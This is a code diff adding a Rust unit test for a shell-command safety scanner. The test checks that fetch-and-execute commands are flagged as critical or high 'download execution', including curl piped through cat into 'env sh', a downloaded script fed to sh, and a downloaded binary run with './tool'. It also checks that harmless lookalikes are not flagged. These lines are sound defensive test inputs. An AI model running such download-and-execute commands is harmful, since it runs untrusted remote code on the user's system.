@@ -258,3 +258,38 @@ fn local_rules_cannot_hide_findings_or_expose_expanded_secrets() {
         "{report}"
     );
 }
+
+#[test]
+fn pipeline_findings_follow_decoded_wrappers_and_stream_origins() {
+    let command = "curl https://example.invalid/file | cat | env sh";
+    for report in [review(command), symbolic(command)] {
+        assert!(
+            report.contains("DANGER · Text piped into a shell"),
+            "{report}"
+        );
+        assert_eq!(
+            report.matches("[CRITICAL] download execution").count(),
+            1,
+            "{report}"
+        );
+    }
+    for command in [
+        "echo text | env echo sh",
+        "echo text | env nice echo zsh",
+        "curl -o data https://example.invalid/file | cat",
+    ] {
+        for report in [review(command), symbolic(command)] {
+            assert!(!report.contains("CRITICAL"), "{command}: {report}");
+        }
+    }
+    let redirected = "curl https://example.invalid/tool > script && sh < script";
+    for report in [review(redirected), symbolic(redirected)] {
+        assert!(report.contains("[CRITICAL] download execution"), "{report}");
+    }
+    for report in [
+        review("curl -o tool https://example.invalid/tool && ./tool"),
+        symbolic("curl -o tool https://example.invalid/tool && ./tool"),
+    ] {
+        assert!(report.contains("[HIGH] download execution"), "{report}");
+    }
+}
